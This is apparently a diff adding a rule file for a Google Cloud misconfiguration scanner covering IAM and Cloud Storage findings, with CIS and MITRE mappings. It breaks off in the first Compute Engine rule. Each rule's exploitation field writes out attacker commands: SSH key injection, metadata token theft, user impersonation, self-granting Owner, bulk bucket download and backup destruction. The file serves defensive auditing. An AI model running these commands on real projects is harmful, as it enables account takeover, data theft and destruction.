@@ -1,0 +1,1157 @@
+# CloudRift GCP Misconfiguration Rules
+# 60 rules covering IAM, Storage, Compute, GKE, Cloud SQL, Network, and Logging
+# References: CIS Google Cloud Platform Foundation Benchmark v2.0
+
+rules:
+  # ============================================================================
+  # IAM Rules (CR-GCP-IAM-001 through CR-GCP-IAM-012)
+  # ============================================================================
+
+  - id: CR-GCP-IAM-001
+    title: "Service account with overprivileged roles"
+    severity: critical
+    service: iam
+    resource_type: service_account
+    description: "A service account has been granted roles that provide significantly more permissions than required for its function, such as roles/owner, roles/editor, or broad admin roles. Overprivileged service accounts violate the principle of least privilege and dramatically expand the blast radius of a compromise."
+    impact: "An attacker who compromises the service account key or workload can leverage the excessive permissions to access, modify, or destroy any resource in the project. This can lead to full project takeover, data exfiltration, cryptomining, or lateral movement to other projects."
+    remediation: "Audit all service account IAM bindings using 'gcloud projects get-iam-policy PROJECT_ID --format=json'. Replace broad roles with custom roles or predefined roles that grant only the minimum permissions needed. Use IAM Recommender to identify and remove unused permissions."
+    exploitation: "Using a compromised overprivileged SA key: gcloud auth activate-service-account --key-file=sa-key.json && gcloud projects get-iam-policy PROJECT_ID to enumerate all bindings. With roles/owner, create new SA keys: gcloud iam service-accounts keys create --iam-account=TARGET_SA@PROJECT.iam.gserviceaccount.com key.json. Pivot to any resource: gcloud compute instances list, gcloud storage ls, gcloud sql instances list."
+    compliance:
+      - "CIS-GCP-1.5"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-7.1"
+    mitre_attack:
+      - "T1078.004"
+    references:
+      - "https://cloud.google.com/iam/docs/understanding-roles"
+      - "https://cloud.google.com/iam/docs/recommender-overview"
+
+  - id: CR-GCP-IAM-002
+    title: "User-managed service account keys exist"
+    severity: high
+    service: iam
+    resource_type: service_account_key
+    description: "User-managed keys have been created for a service account. These long-lived credentials are stored outside of GCP and represent a significant credential theft risk. Unlike GCP-managed keys which are automatically rotated, user-managed keys persist indefinitely unless manually deleted."
+    impact: "If a user-managed key is leaked through source code repositories, logs, or compromised developer workstations, an attacker gains persistent access to the service account's permissions. Keys in JSON format contain the private key material and are immediately usable."
+    remediation: "Eliminate user-managed keys where possible. Use Workload Identity for GKE, attached service accounts for Compute Engine, and Workload Identity Federation for external workloads. List all keys: gcloud iam service-accounts keys list --iam-account=SA_EMAIL --managed-by=user. Delete unnecessary keys: gcloud iam service-accounts keys delete KEY_ID --iam-account=SA_EMAIL."
+    exploitation: "Enumerate SA keys: gcloud iam service-accounts keys list --iam-account=SA@PROJECT.iam.gserviceaccount.com. If key files are found in repos or on disk, authenticate: gcloud auth activate-service-account --key-file=found-key.json. Use truffleHog or gitleaks to scan repos for GCP SA keys matching the JSON format with private_key_id and client_email fields."
+    compliance:
+      - "CIS-GCP-1.4"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-8.6"
+    mitre_attack:
+      - "T1552"
+      - "T1098.001"
+    references:
+      - "https://cloud.google.com/iam/docs/best-practices-for-managing-service-account-keys"
+      - "https://cloud.google.com/iam/docs/creating-managing-service-account-keys"
+
+  - id: CR-GCP-IAM-003
+    title: "Service account key not rotated in over 90 days"
+    severity: high
+    service: iam
+    resource_type: service_account_key
+    description: "A user-managed service account key has not been rotated within 90 days. Long-lived credentials increase the window of opportunity for attackers to exploit compromised keys. Regular key rotation limits the lifespan of any credential that may have been exposed."
+    impact: "An unrotated key that was compromised weeks or months ago provides ongoing unauthorized access. The longer a key exists, the higher the probability it has been exposed through developer machines, CI/CD pipelines, or inadvertent logging."
+    remediation: "Implement automated key rotation. List keys and check creation dates: gcloud iam service-accounts keys list --iam-account=SA_EMAIL --format='table(name,validAfterTime,validBeforeTime)'. Create new key and delete old: gcloud iam service-accounts keys create new-key.json --iam-account=SA_EMAIL && gcloud iam service-accounts keys delete OLD_KEY_ID --iam-account=SA_EMAIL. Prefer Workload Identity Federation to eliminate keys entirely."
+    exploitation: "Enumerate all SA keys across a project to find stale ones: for sa in $(gcloud iam service-accounts list --format='value(email)'); do echo \"=== $sa ===\"; gcloud iam service-accounts keys list --iam-account=$sa --managed-by=user --format='table(name,validAfterTime)'; done. Old keys found in backups, config management systems, or secrets stores may still be valid."
+    compliance:
+      - "CIS-GCP-1.7"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-8.6"
+    mitre_attack:
+      - "T1552"
+      - "T1078.004"
+    references:
+      - "https://cloud.google.com/iam/docs/key-rotation"
+
+  - id: CR-GCP-IAM-004
+    title: "Domain-wide delegation enabled on service account"
+    severity: critical
+    service: iam
+    resource_type: service_account
+    description: "A service account has domain-wide delegation enabled, allowing it to impersonate any user in the Google Workspace domain and access their data through Google APIs. This is an extremely powerful capability that should be severely restricted."
+    impact: "An attacker who compromises a service account with domain-wide delegation can impersonate any user in the entire Google Workspace organization, including administrators. This provides access to Gmail, Drive, Calendar, Admin Console, and all other Workspace data for every user in the domain."
+    remediation: "Review all service accounts with domain-wide delegation: check the Google Workspace Admin Console under Security > API Controls > Domain-wide Delegation. Remove delegation from accounts that do not strictly require it. Restrict the OAuth scopes to the minimum necessary. Use service-specific approaches (like Workspace Events API) instead of delegation where possible."
+    exploitation: "With a compromised SA key that has DWD enabled, impersonate any user: from google.oauth2 import service_account; creds = service_account.Credentials.from_service_account_file('key.json', scopes=['https://www.googleapis.com/auth/gmail.readonly'], subject='admin@domain.com'). Read their Gmail, exfiltrate Drive files, or access Admin SDK to create backdoor admin accounts. Tools: GCPBucketBrute for initial SA key discovery, then custom scripts for DWD abuse."
+    compliance:
+      - "CIS-GCP-1.8"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-7.1"
+    mitre_attack:
+      - "T1078.004"
+      - "T1098"
+      - "T1484"
+    references:
+      - "https://cloud.google.com/iam/docs/domain-wide-delegation"
+      - "https://developers.google.com/identity/protocols/oauth2/service-account#delegatingauthority"
+
+  - id: CR-GCP-IAM-005
+    title: "Primitive roles (Owner/Editor/Viewer) assigned to users or service accounts"
+    severity: high
+    service: iam
+    resource_type: iam_binding
+    description: "Primitive roles (roles/owner, roles/editor, roles/viewer) are assigned at the project level. These legacy roles grant broad permissions across all services in the project and do not adhere to the principle of least privilege. Predefined or custom roles should be used instead."
+    impact: "roles/editor grants read-write access to most GCP resources and can be leveraged to modify compute instances, access storage buckets, alter network configurations, and deploy workloads. roles/owner additionally grants the ability to manage IAM policies, potentially creating persistence mechanisms."
+    remediation: "List all primitive role bindings: gcloud projects get-iam-policy PROJECT_ID --format=json | jq '.bindings[] | select(.role | startswith(\"roles/owner\") or startswith(\"roles/editor\") or startswith(\"roles/viewer\"))'. Replace with predefined roles scoped to specific services. Use IAM Recommender: gcloud recommender recommendations list --recommender=google.iam.policy.Recommender --project=PROJECT_ID."
+    exploitation: "With roles/editor, modify compute instances to inject SSH keys: gcloud compute instances add-metadata INSTANCE --metadata=ssh-keys=\"attacker:ssh-rsa AAAA...\". Create new service account keys: gcloud iam service-accounts keys create key.json --iam-account=SA_EMAIL. Deploy a reverse shell as a Cloud Function or modify an existing one."
+    compliance:
+      - "CIS-GCP-1.5"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-7.1"
+    mitre_attack:
+      - "T1078.004"
+      - "T1098"
+    references:
+      - "https://cloud.google.com/iam/docs/understanding-roles#primitive_roles"
+
+  - id: CR-GCP-IAM-006
+    title: "allUsers binding in IAM policy"
+    severity: critical
+    service: iam
+    resource_type: iam_binding
+    description: "An IAM policy binding includes the special member 'allUsers', which grants access to anyone on the internet without any authentication. This effectively makes the resource publicly accessible to the entire world."
+    impact: "Any resource with allUsers access is exposed to the public internet. For storage buckets, this means data exfiltration. For Cloud Functions, this means unauthenticated invocation. For Pub/Sub topics, this means message injection. The exposure is not limited to the GCP ecosystem and is accessible from any IP address."
+    remediation: "Find all allUsers bindings: gcloud asset search-all-iam-policies --query='policy:allUsers' --project=PROJECT_ID. Remove allUsers from each binding: gcloud projects remove-iam-policy-binding PROJECT_ID --member='allUsers' --role=ROLE. Enable the Organization Policy constraint constraints/iam.allowedPolicyMemberDomains to prevent future allUsers bindings."
+    exploitation: "Enumerate publicly accessible resources: gsutil ls gs://BUCKET_NAME (no auth needed for public buckets). Invoke public Cloud Functions: curl https://REGION-PROJECT_ID.cloudfunctions.net/FUNCTION_NAME. Use GCPBucketBrute or cloud_enum to discover public GCP resources by brute-forcing common bucket and project names."
+    compliance:
+      - "CIS-GCP-1.1"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-7.1"
+    mitre_attack:
+      - "T1530"
+      - "T1190"
+    references:
+      - "https://cloud.google.com/iam/docs/overview#all-users"
+      - "https://cloud.google.com/storage/docs/access-control/making-data-public"
+
+  - id: CR-GCP-IAM-007
+    title: "allAuthenticatedUsers binding in IAM policy"
+    severity: critical
+    service: iam
+    resource_type: iam_binding
+    description: "An IAM policy binding includes the special member 'allAuthenticatedUsers', which grants access to anyone who is authenticated with a Google account. This includes personal Gmail accounts and is not restricted to the organization's domain."
+    impact: "Any person with a free Google account can access the resource. This provides virtually no meaningful access control since Google accounts are trivially created. Data exposure, unauthorized function invocation, or resource abuse can occur from any authenticated Google identity worldwide."
+    remediation: "Find all allAuthenticatedUsers bindings: gcloud asset search-all-iam-policies --query='policy:allAuthenticatedUsers' --project=PROJECT_ID. Remove the bindings and replace with specific group or domain-based access. Enable the Organization Policy constraint constraints/iam.allowedPolicyMemberDomains to restrict bindings to the organization's domain."
+    exploitation: "Create a free Google account and use it to access resources: gcloud auth login (with personal account). Access storage: gsutil ls gs://BUCKET_NAME. Invoke Cloud Functions with any Google OAuth token. The barrier to exploitation is effectively zero since Google accounts are free."
+    compliance:
+      - "CIS-GCP-1.1"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-7.1"
+    mitre_attack:
+      - "T1530"
+      - "T1078"
+    references:
+      - "https://cloud.google.com/iam/docs/overview#all-authenticated-users"
+
+  - id: CR-GCP-IAM-008
+    title: "Service account impersonation misconfigured"
+    severity: high
+    service: iam
+    resource_type: service_account
+    description: "The roles/iam.serviceAccountTokenCreator or roles/iam.serviceAccountUser role is granted too broadly, allowing unauthorized principals to impersonate service accounts. Service account impersonation allows generating access tokens, ID tokens, or signing blobs as the target service account."
+    impact: "An attacker with serviceAccountTokenCreator on a privileged SA can generate short-lived tokens and act as that SA without possessing its key. This enables privilege escalation from a low-privileged account to a high-privileged service account, bypassing the need to steal key material."
+    remediation: "Audit who can impersonate each SA: gcloud iam service-accounts get-iam-policy SA_EMAIL. Remove overly broad bindings of roles/iam.serviceAccountTokenCreator and roles/iam.serviceAccountUser. Grant impersonation permissions only to specific principals that require them and only on specific service accounts."
+    exploitation: "Enumerate impersonation permissions: gcloud iam service-accounts get-iam-policy SA_EMAIL --format=json. If you have serviceAccountTokenCreator, generate an access token: gcloud auth print-access-token --impersonate-service-account=TARGET_SA@PROJECT.iam.gserviceaccount.com. Use the token to access resources as the target SA. Chain impersonation across SAs for multi-hop privilege escalation."
+    compliance:
+      - "CIS-GCP-1.6"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-7.1"
+    mitre_attack:
+      - "T1078.004"
+      - "T1098.001"
+    references:
+      - "https://cloud.google.com/iam/docs/impersonating-service-accounts"
+      - "https://cloud.google.com/iam/docs/understanding-roles#iam.serviceAccountTokenCreator"
+
+  - id: CR-GCP-IAM-009
+    title: "Default service account in use"
+    severity: medium
+    service: iam
+    resource_type: service_account
+    description: "GCP resources are using the default Compute Engine or App Engine service account (PROJECT_NUMBER-compute@developer.gserviceaccount.com or PROJECT_ID@appspot.gserviceaccount.com). Default service accounts are automatically granted the Editor role, providing excessive permissions."
+    impact: "Default service accounts with the Editor role have read-write access to most project resources. Workloads using the default SA inherit these broad permissions, increasing the blast radius if the workload is compromised. The default SA is also a well-known target for attackers."
+    remediation: "Create dedicated service accounts for each workload with minimal permissions. Update resources to use the dedicated SA: gcloud compute instances set-service-account INSTANCE --service-account=DEDICATED_SA@PROJECT.iam.gserviceaccount.com --scopes=cloud-platform. Remove the Editor role from the default SA. Consider disabling automatic role grants for default SAs via org policy."
+    exploitation: "From a compromised Compute Engine instance using the default SA, access the metadata server: curl -H 'Metadata-Flavor: Google' http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token. Use the token to enumerate and access project resources. With Editor role, modify other instances, access storage, or create new credentials."
+    compliance:
+      - "CIS-GCP-1.5"
+      - "CIS-GCP-4.2"
+      - "SOC2-CC6.1"
+    mitre_attack:
+      - "T1078.004"
+      - "T1552.005"
+    references:
+      - "https://cloud.google.com/compute/docs/access/service-accounts#default_service_account"
+
+  - id: CR-GCP-IAM-010
+    title: "Service account with admin privileges"
+    severity: critical
+    service: iam
+    resource_type: service_account
+    description: "A service account has been granted administrative roles such as roles/iam.admin, roles/resourcemanager.projectIamAdmin, roles/compute.admin, or roles/storage.admin. Admin roles grant the ability to manage resources and permissions, far exceeding what most workloads require."
+    impact: "A compromised service account with admin roles can create new credentials, modify IAM policies to grant persistent access, delete audit logs, or destroy resources. roles/iam.admin specifically allows modifying any IAM policy in the project, enabling complete takeover."
+    remediation: "Replace admin roles with more specific roles. For example, replace roles/compute.admin with roles/compute.instanceAdmin.v1 scoped to specific instances. Use IAM Conditions to restrict admin access to specific resources or time windows. Audit admin role assignments: gcloud projects get-iam-policy PROJECT_ID --format=json | jq '.bindings[] | select(.role | contains(\"admin\"))'."
+    exploitation: "With roles/iam.admin on a SA, grant yourself Owner: gcloud projects add-iam-policy-binding PROJECT_ID --member='serviceAccount:COMPROMISED_SA' --role='roles/owner'. With roles/compute.admin, inject SSH keys into all instances: gcloud compute project-info add-metadata --metadata=ssh-keys=\"attacker:ssh-rsa AAAA...\". Create backdoor SAs with keys for persistence."
+    compliance:
+      - "CIS-GCP-1.5"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-7.1"
+    mitre_attack:
+      - "T1078.004"
+      - "T1098"
+      - "T1136.003"
+    references:
+      - "https://cloud.google.com/iam/docs/understanding-roles"
+
+  - id: CR-GCP-IAM-011
+    title: "Cross-project service account usage"
+    severity: medium
+    service: iam
+    resource_type: service_account
+    description: "A service account from one project is granted IAM roles in a different project. While this is sometimes necessary for multi-project architectures, it creates cross-project trust relationships that expand the blast radius of a compromise and complicate access auditing."
+    impact: "Compromising the source project grants access to the target project through the cross-project service account. This lateral movement path may not be immediately obvious during incident response. Changes to the SA in the source project (like key creation) automatically affect the target project."
+    remediation: "Audit cross-project SA usage: gcloud asset search-all-iam-policies --query='policy:iam.gserviceaccount.com' --scope=organizations/ORG_ID. Where possible, use dedicated SAs in each project. If cross-project access is required, use Workload Identity Federation or VPC Service Controls to restrict the access scope."
+    exploitation: "After compromising Project A, enumerate cross-project bindings: gcloud projects get-iam-policy PROJECT_B --format=json | grep PROJECT_A. If a SA from Project A has roles in Project B, impersonate it to pivot: gcloud auth activate-service-account --key-file=project-a-sa-key.json && gcloud compute instances list --project=PROJECT_B."
+    compliance:
+      - "CIS-GCP-1.1"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-7.1"
+    mitre_attack:
+      - "T1078.004"
+      - "T1537"
+    references:
+      - "https://cloud.google.com/iam/docs/granting-changing-revoking-access"
+
+  - id: CR-GCP-IAM-012
+    title: "IAM policy binding allows external identities"
+    severity: high
+    service: iam
+    resource_type: iam_binding
+    description: "IAM policy bindings include members from outside the organization's domain, such as personal Gmail accounts (user:attacker@gmail.com), external service accounts, or external groups. This creates trust relationships with entities not controlled by the organization."
+    impact: "External identities can access project resources without organizational oversight. These accounts are not subject to the organization's security controls such as MFA enforcement, password policies, or session management. An attacker can register a Gmail account matching an expected email pattern."
+    remediation: "Enable the Organization Policy constraint constraints/iam.allowedPolicyMemberDomains to restrict IAM bindings to approved domains. Audit existing external bindings: gcloud projects get-iam-policy PROJECT_ID --format=json | jq '.bindings[].members[] | select(contains(\"gmail.com\") or (contains(\"gserviceaccount.com\") | not and contains(\"@\")))'. Remove unauthorized external identities."
+    exploitation: "If a project allows external identities and you can get an IAM binding added (social engineering, typo in email), use a controlled Google account to access resources. Enumerate external members: gcloud projects get-iam-policy PROJECT_ID --format=json. Register look-alike domains to intercept mistakenly granted access."
+    compliance:
+      - "CIS-GCP-1.1"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-7.1"
+    mitre_attack:
+      - "T1078"
+      - "T1136"
+    references:
+      - "https://cloud.google.com/resource-manager/docs/organization-policy/restricting-domains"
+
+  # ============================================================================
+  # Cloud Storage Rules (CR-GCP-GCS-001 through CR-GCP-GCS-010)
+  # ============================================================================
+
+  - id: CR-GCP-GCS-001
+    title: "Cloud Storage bucket publicly accessible"
+    severity: critical
+    service: storage
+    resource_type: bucket
+    description: "A Cloud Storage bucket has IAM bindings or ACLs that grant access to allUsers or allAuthenticatedUsers, making the bucket's contents accessible to the public internet. This is the most common source of cloud data breaches involving GCP."
+    impact: "All objects in the bucket are accessible to anyone on the internet. Sensitive data including PII, credentials, source code, database backups, and intellectual property can be downloaded without authentication. Public buckets are actively scanned by automated tools and threat actors."
+    remediation: "Remove public access: gsutil iam ch -d allUsers gs://BUCKET_NAME && gsutil iam ch -d allAuthenticatedUsers gs://BUCKET_NAME. Enable the Organization Policy constraint storage.publicAccessPrevention. Set public access prevention on the bucket: gsutil pap set enforced gs://BUCKET_NAME."
+    exploitation: "Discover public buckets: use GCPBucketBrute, cloud_enum, or manual enumeration with gsutil ls gs://COMPANY-NAME-backup (no auth). List contents: gsutil ls -r gs://PUBLIC_BUCKET/. Download sensitive data: gsutil cp gs://PUBLIC_BUCKET/db-backup.sql.gz . Automated scanners like Bucket Finder continuously crawl for public GCP buckets."
+    compliance:
+      - "CIS-GCP-5.1"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-7.1"
+    mitre_attack:
+      - "T1530"
+      - "T1619"
+    references:
+      - "https://cloud.google.com/storage/docs/public-access-prevention"
+      - "https://cloud.google.com/storage/docs/access-control"
+
+  - id: CR-GCP-GCS-002
+    title: "Uniform bucket-level access not enabled"
+    severity: medium
+    service: storage
+    resource_type: bucket
+    description: "A Cloud Storage bucket does not have uniform bucket-level access enabled, meaning access is controlled by both IAM policies and legacy ACLs. This dual access control model increases complexity and the risk of misconfiguration."
+    impact: "With fine-grained access, individual objects can have ACLs that differ from the bucket-level IAM policy. An administrator may believe the bucket is private based on IAM, while individual objects are publicly accessible via ACLs. This makes comprehensive access auditing extremely difficult."
+    remediation: "Enable uniform bucket-level access: gsutil uniformbucketlevelaccess set on gs://BUCKET_NAME. This is a one-way operation and cannot be reversed after 90 days. Migrate object ACLs to IAM policies before enabling. Verify: gsutil uniformbucketlevelaccess get gs://BUCKET_NAME."
+    exploitation: "Enumerate buckets without uniform access: for bucket in $(gsutil ls); do echo \"$bucket: $(gsutil uniformbucketlevelaccess get $bucket)\"; done. With fine-grained access, check individual object ACLs for public access: gsutil acl get gs://BUCKET_NAME/OBJECT. Some objects may be public even if the bucket IAM appears restrictive."
+    compliance:
+      - "CIS-GCP-5.2"
+      - "SOC2-CC6.1"
+    mitre_attack:
+      - "T1530"
+    references:
+      - "https://cloud.google.com/storage/docs/uniform-bucket-level-access"
+
+  - id: CR-GCP-GCS-003
+    title: "Bucket not using Customer-Managed Encryption Keys (CMEK)"
+    severity: medium
+    service: storage
+    resource_type: bucket
+    description: "A Cloud Storage bucket is using Google-managed encryption keys instead of Customer-Managed Encryption Keys (CMEK) through Cloud KMS. While data is encrypted at rest by default, CMEK provides additional control over the encryption keys including rotation schedules, access policies, and the ability to revoke access."
+    impact: "Without CMEK, the organization cannot independently control or revoke access to the encryption keys. In a compliance audit, the inability to demonstrate cryptographic key management may result in findings. Data cannot be cryptographically shredded by destroying the key."
+    remediation: "Create a Cloud KMS key and set it as the default encryption key for the bucket: gsutil kms authorize -p PROJECT_ID -k projects/PROJECT/locations/LOCATION/keyRings/RING/cryptoKeys/KEY. Apply to bucket: gsutil kms encryption -k projects/PROJECT/locations/LOCATION/keyRings/RING/cryptoKeys/KEY gs://BUCKET_NAME."
+    exploitation: "CMEK absence is primarily a governance gap. However, without CMEK the organization cannot cryptographically destroy data by revoking key access, which may matter in incident response (preventing attacker access to exfiltrated encrypted data). Enumerate buckets without CMEK: gsutil ls -L gs://BUCKET | grep 'Default KMS key'."
+    compliance:
+      - "CIS-GCP-5.2"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-3.5"
+    mitre_attack:
+      - "T1530"
+    references:
+      - "https://cloud.google.com/storage/docs/encryption/customer-managed-keys"
+
+  - id: CR-GCP-GCS-004
+    title: "Bucket without retention policy"
+    severity: low
+    service: storage
+    resource_type: bucket
+    description: "A Cloud Storage bucket does not have a retention policy configured. Retention policies prevent the deletion or modification of objects for a specified period, which is important for compliance, legal hold, and data protection against ransomware or accidental deletion."
+    impact: "Without a retention policy, objects can be deleted or overwritten at any time. This leaves data vulnerable to ransomware attacks where an attacker deletes or encrypts data, or to insider threats involving unauthorized data destruction."
+    remediation: "Set a retention policy on the bucket: gsutil retention set DURATION gs://BUCKET_NAME (e.g., '365d' for 365 days). Lock the retention policy to make it permanent: gsutil retention lock gs://BUCKET_NAME. For compliance use cases, also enable bucket lock after the retention policy is set."
+    exploitation: "Without retention, an attacker with storage.objects.delete permission can destroy all data: gsutil -m rm -r gs://BUCKET_NAME/**. In ransomware scenarios, data is deleted and the attacker demands payment for recovery. Versioning without retention still allows deletion of all versions."
+    compliance:
+      - "SOC2-CC6.1"
+      - "PCI-DSS-3.1"
+    mitre_attack:
+      - "T1485"
+    references:
+      - "https://cloud.google.com/storage/docs/bucket-lock"
+
+  - id: CR-GCP-GCS-005
+    title: "Bucket versioning not enabled"
+    severity: medium
+    service: storage
+    resource_type: bucket
+    description: "A Cloud Storage bucket does not have object versioning enabled. Without versioning, overwritten or deleted objects cannot be recovered. Versioning maintains a complete history of object modifications and deletions."
+    impact: "Accidental or malicious deletion of objects is permanent. An attacker who gains write access can overwrite objects with malicious content (such as modified JavaScript files served to users) with no way to detect the change or recover the original. Data recovery from ransomware is not possible."
+    remediation: "Enable versioning on the bucket: gsutil versioning set on gs://BUCKET_NAME. Combine with lifecycle rules to manage version retention and costs: gsutil lifecycle set lifecycle-config.json gs://BUCKET_NAME. Verify: gsutil versioning get gs://BUCKET_NAME."
+    exploitation: "With storage.objects.create and storage.objects.delete permissions on a non-versioned bucket, overwrite application assets with malicious versions: gsutil cp malicious.js gs://BUCKET_NAME/app.js. The original is permanently lost. This is effective for supply chain attacks targeting web applications serving static assets from GCS."
+    compliance:
+      - "CIS-GCP-5.1"
+      - "SOC2-CC6.1"
+    mitre_attack:
+      - "T1485"
+      - "T1530"
+    references:
+      - "https://cloud.google.com/storage/docs/object-versioning"
+
+  - id: CR-GCP-GCS-006
+    title: "Bucket access logging not enabled"
+    severity: medium
+    service: storage
+    resource_type: bucket
+    description: "Access logging is not enabled for a Cloud Storage bucket. Without access logs, there is no record of who accessed which objects, making it impossible to detect unauthorized data access or investigate security incidents involving the bucket."
+    impact: "Data exfiltration from the bucket cannot be detected through bucket access logs. Incident response is severely hampered when there is no audit trail of object-level read and write operations. Compliance requirements for data access monitoring may not be met."
+    remediation: "Enable access logging by setting a log bucket: gsutil logging set on -b gs://LOG_BUCKET gs://TARGET_BUCKET. Alternatively, enable Cloud Audit Logs data access logging for Cloud Storage: gcloud projects get-iam-policy PROJECT_ID, then add DATA_READ and DATA_WRITE audit log configs for storage.googleapis.com."
+    exploitation: "Without access logging, an attacker can exfiltrate data from the bucket without leaving traces specific to object access. After gaining credentials, download sensitive objects: gsutil cp gs://BUCKET/sensitive-data.csv . The access will not appear in bucket access logs, only potentially in Cloud Audit Logs if data access logging is separately enabled."
+    compliance:
+      - "CIS-GCP-5.1"
+      - "SOC2-CC7.1"
+      - "PCI-DSS-10.2"
+    mitre_attack:
+      - "T1530"
+      - "T1562.008"
+    references:
+      - "https://cloud.google.com/storage/docs/access-logs"
+
+  - id: CR-GCP-GCS-007
+    title: "Bucket ACL grants allUsers access"
+    severity: critical
+    service: storage
+    resource_type: bucket_acl
+    description: "A Cloud Storage bucket has an ACL entry that grants access to allUsers, making the bucket publicly accessible. This is distinct from IAM-based allUsers access and applies when uniform bucket-level access is not enabled."
+    impact: "The bucket and all its objects are accessible to anyone on the internet. Sensitive data can be freely downloaded. ACL-based public access is often missed by security teams focusing only on IAM policies, making it a persistent blind spot."
+    remediation: "Remove allUsers from the bucket ACL: gsutil acl ch -d AllUsers gs://BUCKET_NAME. Enable uniform bucket-level access to prevent ACL-based access: gsutil uniformbucketlevelaccess set on gs://BUCKET_NAME. Set public access prevention: gsutil pap set enforced gs://BUCKET_NAME."
+    exploitation: "Discover buckets with public ACLs using GCPBucketBrute or cloud_enum. Access without any authentication: curl https://storage.googleapis.com/BUCKET_NAME/OBJECT. List bucket contents: curl https://storage.googleapis.com/storage/v1/b/BUCKET_NAME/o. Download objects directly via URL."
+    compliance:
+      - "CIS-GCP-5.1"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-7.1"
+    mitre_attack:
+      - "T1530"
+      - "T1619"
+    references:
+      - "https://cloud.google.com/storage/docs/access-control/lists"
+
+  - id: CR-GCP-GCS-008
+    title: "Bucket without lifecycle management"
+    severity: info
+    service: storage
+    resource_type: bucket
+    description: "A Cloud Storage bucket does not have lifecycle management rules configured. Lifecycle rules automate the deletion or archival of objects based on age, creation date, or storage class, helping manage costs and enforce data retention policies."
+    impact: "Without lifecycle rules, old data accumulates indefinitely, increasing storage costs and the volume of data exposed in a breach. Sensitive data that should have been deleted per retention policies may persist. Stale data increases the attack surface."
+    remediation: "Create a lifecycle configuration JSON file and apply it: gsutil lifecycle set lifecycle.json gs://BUCKET_NAME. Example rule to delete objects older than 365 days: {\"rule\": [{\"action\": {\"type\": \"Delete\"}, \"condition\": {\"age\": 365}}]}. Verify: gsutil lifecycle get gs://BUCKET_NAME."
+    exploitation: "Without lifecycle management, historical data remains accessible. An attacker with bucket access can enumerate and download old objects that may contain sensitive information from years past: gsutil ls -l gs://BUCKET_NAME/ | sort -k2. Old database exports, log files, or config files with credentials are common finds."
+    compliance:
+      - "SOC2-CC6.1"
+    mitre_attack:
+      - "T1530"
+    references:
+      - "https://cloud.google.com/storage/docs/lifecycle"
+
+  - id: CR-GCP-GCS-009
+    title: "Bucket allows allAuthenticatedUsers"
+    severity: critical
+    service: storage
+    resource_type: bucket
+    description: "A Cloud Storage bucket has IAM bindings or ACLs that grant access to allAuthenticatedUsers. This grants access to anyone with a Google account, including personal Gmail accounts not associated with the organization."
+    impact: "Any person with a Google account (including free Gmail accounts) can access the bucket's contents. This provides negligible access control since Google accounts are free to create. Sensitive data is effectively public with a minimal authentication barrier."
+    remediation: "Remove allAuthenticatedUsers from IAM and ACLs: gsutil iam ch -d allAuthenticatedUsers gs://BUCKET_NAME. Enable public access prevention at the bucket or organization level. Restrict access to specific groups or service accounts within the organization's domain."
+    exploitation: "Create a free Gmail account and authenticate: gcloud auth login. Access the bucket: gsutil ls gs://BUCKET_NAME. Download all contents: gsutil -m cp -r gs://BUCKET_NAME ./exfiltrated/. The authentication requirement is trivially satisfied by any Google account."
+    compliance:
+      - "CIS-GCP-5.1"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-7.1"
+    mitre_attack:
+      - "T1530"
+      - "T1619"
+    references:
+      - "https://cloud.google.com/storage/docs/access-control/making-data-public"
+
+  - id: CR-GCP-GCS-010
+    title: "Bucket without object versioning for backup data"
+    severity: low
+    service: storage
+    resource_type: bucket
+    description: "A Cloud Storage bucket used for backup storage does not have object versioning enabled. For backup buckets, versioning provides an additional layer of protection against accidental overwrite or deletion of backup data."
+    impact: "If backup objects are overwritten or deleted (accidentally or by an attacker), the data is permanently lost. In a ransomware scenario, an attacker who gains write access can destroy backups, eliminating the recovery option and maximizing leverage."
+    remediation: "Enable versioning on backup buckets: gsutil versioning set on gs://BACKUP_BUCKET. Combine with Object Lock or retention policies for immutable backups: gsutil retention set DURATION gs://BACKUP_BUCKET. Consider using dual-region buckets for geographic redundancy."
+    exploitation: "An attacker targeting disaster recovery: 1) Identify backup buckets by naming convention (gsutil ls | grep -i backup). 2) Without versioning, overwrite backups with empty files: gsutil cp /dev/null gs://BACKUP_BUCKET/latest-backup.tar.gz. 3) Delete originals: gsutil rm gs://BACKUP_BUCKET/**. Recovery is now impossible."
+    compliance:
+      - "SOC2-CC6.1"
+      - "PCI-DSS-3.1"
+    mitre_attack:
+      - "T1485"
+    references:
+      - "https://cloud.google.com/storage/docs/object-versioning"
+
+  # ============================================================================
+  # Compute Engine Rules (CR-GCP-CE-001 through CR-GCP-CE-010)
+  # ============================================================================
+
+  - id: CR-GCP-CE-001
+    title: "Firewall rule allows SSH from 0.0.0.0/0"
+    severity: critical
+    service: compute
+    resource_type: firewall_rule
+    description: "A VPC firewall rule allows SSH (TCP port 22) traffic from any source IP (0.0.0.0/0). This exposes SSH services to the entire internet, allowing brute force attacks, exploitation of SSH vulnerabilities, and unauthorized access attempts from any location."
+    impact: "Internet-facing SSH services are prime targets for automated brute force attacks and exploitation of SSH vulnerabilities. Compromised SSH access provides direct command-line access to the instance, enabling data theft, lateral movement, and persistence establishment."
+    remediation: "Restrict SSH access to specific IP ranges: gcloud compute firewall-rules update RULE_NAME --source-ranges=TRUSTED_CIDR. Use Identity-Aware Proxy (IAP) for SSH access instead: gcloud compute firewall-rules create allow-ssh-iap --direction=INGRESS --action=ALLOW --rules=tcp:22 --source-ranges=35.235.240.0/20 --target-tags=allow-iap-ssh. Delete overly permissive rules: gcloud compute firewall-rules delete RULE_NAME."
